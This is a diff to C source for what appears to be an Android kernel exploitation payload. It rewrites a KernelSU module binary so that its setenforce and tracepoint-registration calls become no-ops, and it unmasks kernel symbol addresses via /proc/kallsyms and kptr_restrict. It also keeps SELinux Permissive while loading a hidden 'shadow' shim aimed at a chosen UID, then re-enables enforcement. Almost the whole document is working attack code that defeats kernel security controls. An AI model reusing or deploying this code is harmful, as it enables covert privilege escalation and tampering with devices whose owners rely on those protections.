@@ -1084,7 +1084,7 @@ static int kallsyms_patch(unsigned char *d,size_t len,int *pfound,int *pmissing)
 #define O3_ELF_SHT_SYMTAB 2u
 #define O3_ELF_SHT_RELA   4u
 #define O3_R_AARCH64_CALL26 283u
-static int ksu_nop_tp_register(unsigned char *b,size_t len,unsigned long long *off_out){
+static int ksu_nop_sym_calls(unsigned char *b,size_t len,const char *symname,const char *reloc_tag,unsigned long long *off_out){
   if(len<64||b[0]!=0x7f||b[1]!='E'||b[2]!='L'||b[3]!='F'||b[4]!=2)return -1;
   unsigned long long shoff; unsigned short shentsize=0,shnum=0;
   memcpy(&shoff,b+0x28,8); memcpy(&shentsize,b+0x3a,2);
@@ -1106,8 +1106,8 @@ static int ksu_nop_tp_register(unsigned char *b,size_t len,unsigned long long *o
   for(i=0;i<cnt;i++){
     unsigned char*sy=b+symoff+(size_t)i*symentsize; unsigned int no=0; unsigned short shndx=0;
     memcpy(&no,sy,4); memcpy(&shndx,sy+6,2);
-    if(shndx!=0||no>=strsize)continue;
-    if(!strcmp((const char*)(b+stroff+no),"tracepoint_probe_register_prio")){tgt=i;break;}
+    if(no>=strsize)continue;
+    if(!strcmp((const char*)(b+stroff+no),symname)){tgt=i;break;}
   }
   if(tgt<0)return -1;
   int n=0;
@@ -1134,7 +1134,7 @@ static int ksu_nop_tp_register(unsigned char *b,size_t len,unsigned long long *o
            2) mark the relocation R_AARCH64_NONE (r_info=0) so the loader skips it. */
       b[toff+r_off]=0x00; b[toff+r_off+1]=0x00; b[toff+r_off+2]=0x80; b[toff+r_off+3]=0x52;
       { unsigned long long z=0; memcpy(r+8,&z,8); memcpy(r+16,&z,8); }
-      printf("KSU_TP_NOP_RELOC off=0x%llx sym=%u type=%u -> mov w0,#0 + R_AARCH64_NONE",r_off,sym,rtype); putchar(10); fflush(stdout);
+      printf("%s off=0x%llx sym=%u type=%u -> mov w0,#0 + R_AARCH64_NONE",reloc_tag,r_off,sym,rtype); putchar(10); fflush(stdout);
       if(off_out&&!n)*off_out=toff+r_off;
       n++;
     }
@@ -1145,9 +1145,16 @@ static int ksu_try_load(unsigned char *b,size_t len,unsigned long long slide,con
   printf("KSU_BLOB len=%zu slide=0x%llx origin=%s",len,slide,origin); putchar(10); fflush(stdout);
   stage_note("KSU_BLOB_OK");
   if(getenv("O3P_O1_SHADOW")){
-   unsigned long long toff=0; int nop=ksu_nop_tp_register(b,len,&toff);
+   unsigned long long toff=0; int nop=ksu_nop_sym_calls(b,len,"tracepoint_probe_register_prio","KSU_TP_NOP_RELOC",&toff);
    if(nop>0){printf("KSU_TP_NOP n=%d off=0x%llx",nop,toff);putchar(10);fflush(stdout);stage_note("KSU_TP_NOP");}
    else {printf("KSU_TP_NOP n=%d pattern_not_found",nop);putchar(10);fflush(stdout);}
+   /* KSU's late-load path restores SELinux Enforcing before our shim runs and
+      needs /proc/kallsyms: keep the stage-0 Permissive state until the shim is
+      live, then restore Enforcing ourselves (SELINUX_RESTORE).  Same safe
+      rewrite on the LKM copy: mov w0,#0 + R_AARCH64_NONE. */
+   unsigned long long seoff=0; int sen=ksu_nop_sym_calls(b,len,"setenforce","KSU_SE_NOP_RELOC",&seoff);
+   if(sen>0){printf("KSU_SE_NOP n=%d off=0x%llx",sen,seoff);putchar(10);fflush(stdout);stage_note("KSU_SE_NOP");}
+   else {printf("KSU_SE_NOP n=%d pattern_not_found",sen);putchar(10);fflush(stdout);}
   }
   int ksf=0,ksm=0,ksfound=0;
   int kres=-1;
@@ -1246,19 +1253,23 @@ static size_t g_sh_len;
 static int g_sh_ready;
 static struct o3_shadow_cfg g_sh_cfg;
 
+static int g_ksym_diag, g_ksym_masked;
 static int ksym_lookup(const char *const *names, unsigned long long *out, int n){
   int i; for(i=0;i<n;i++) out[i]=0;
-  int old=kptr_get(); if(old<0)return 0;
-  if(old!=0 && kptr_set(0))return 0;
+  g_ksym_diag=0; g_ksym_masked=0;
+  int old=kptr_get(); if(old<0){g_ksym_diag=-1;return 0;}
+  if(old!=0 && kptr_set(0)){g_ksym_diag=-2;return 0;}
   FILE *f=fopen("/proc/kallsyms","r");
-  if(!f){ if(old!=0)kptr_set(old); return 0; }
+  if(!f){ g_ksym_diag=-3; if(old!=0)kptr_set(old); return 0; }
   char line[512], nm[192]; unsigned long long a; char t; int found=0;
   while(fgets(line,sizeof line,f)){
-    if(sscanf(line,"%llx %c %191s",&a,&t,nm)!=3||!a)continue;
+    if(sscanf(line,"%llx %c %191s",&a,&t,nm)!=3)continue;
+    if(!a){g_ksym_masked++;continue;}
     for(i=0;i<n;i++) if(!out[i]&&!strcmp(nm,names[i])){ out[i]=a; found++; break; }
     if(found==n)break;
   }
   fclose(f); if(old!=0)kptr_set(old);
+  if(!found)g_ksym_diag=-4;
   return found;
 }
 static unsigned int o3_shadow_uid(void){
@@ -1395,6 +1406,23 @@ static int o3_shadow_prepare(void){
   g_sh_ready=1;
   return 0;
 }
+static int write_str_file(const char *path,const char *s){
+  int fd=open(path,O_WRONLY); if(fd<0)return -errno;
+  size_t n=strlen(s); ssize_t w=write(fd,s,n); int e=errno; close(fd);
+  return w==(ssize_t)n?0:-e;
+}
+/* KSU's late-load would set SELinux Enforcing before the shim can read
+ * /proc/kallsyms.  The payload neutralises that call and restores Enforcing
+ * itself once the shim is live. */
+static int selinux_restore_enforcing(void){
+  int rc=write_str_file("/sys/fs/selinux/enforce","1\n");
+  if(rc!=0){ usleep(20000); rc=write_str_file("/sys/fs/selinux/enforce","1"); }
+  char b[8]={0}; int n=0; int fd=open("/sys/fs/selinux/enforce",O_RDONLY);
+  if(fd>=0){ n=(int)read(fd,b,7); close(fd); if(n>0)b[n]=0; else n=0; }
+  printf("SELINUX_RESTORE rc=%d enforce=%s",rc,b); putchar(10); fflush(stdout);
+  {char m[64];snprintf(m,sizeof m,"SELINUX_RESTORE rc=%d",rc);stage_note(m);}
+  return rc;
+}
 static int o3_shadow_install(void){
   if(!g_sh_ready||!g_sh_buf)return -1;
   stage_note("O3SHADOW_BEGIN");
@@ -1404,7 +1432,11 @@ static int o3_shadow_install(void){
   g_sh_cfg.ksu_patch_text=a[3]; g_sh_cfg.ksu_sys_enter_handler=a[4];
   printf("O3SHADOW_SYM got=%d disp=0x%llx nr=0x%llx fd=0x%llx patch=0x%llx handler=0x%llx",
     got,a[0],a[1],a[2],a[3],a[4]); putchar(10); fflush(stdout);
-  if(!a[0]||!a[1]||!a[2]||!a[4]){ free(g_sh_buf); g_sh_buf=0; g_sh_ready=0; stage_note("O3SHADOW_SYM_MISSING"); return -1; }
+  if(!a[0]||!a[1]||!a[2]||!a[4]){
+    printf("O3SHADOW_SYM_DIAG diag=%d masked=%d",g_ksym_diag,g_ksym_masked); putchar(10); fflush(stdout);
+    o3_shadow_report("after-sym-fail"); klog_dump("O3SHADOW_KLOG");
+    free(g_sh_buf); g_sh_buf=0; g_sh_ready=0; stage_note("O3SHADOW_SYM_MISSING"); return -1;
+  }
   int cr=o3_shadow_write_cfg(g_sh_buf,g_sh_len,&g_sh_cfg);
   if(cr){ printf("O3SHADOW_CFG_FAIL rc=%d",cr); putchar(10); fflush(stdout); free(g_sh_buf); g_sh_buf=0; g_sh_ready=0; stage_note("O3SHADOW_CFG_FAIL"); return -1; }
   int rc=o3_finit_buf(g_sh_buf,g_sh_len,"o3ksu_shadow");
@@ -1412,7 +1444,7 @@ static int o3_shadow_install(void){
   int present=mod_present("o3ksu_shadow");
   printf("O3SHADOW_LOAD rc=%d target_uid=%u shim=%d",rc,g_sh_cfg.target_uid,present); putchar(10); fflush(stdout);
   { char m[128]; snprintf(m,sizeof m,"O3SHADOW_LOAD rc=%d",rc); stage_note(m); }
-  if(rc==0&&present==1) o3_shadow_report("after-load-ok");
+  if(rc==0&&present==1){ selinux_restore_enforcing(); o3_shadow_report("after-load-ok"); }
   else { o3_shadow_report("after-load-fail"); klog_dump("O3SHADOW_KLOG"); if(rc==0)rc=-2; }
   return rc;
 }
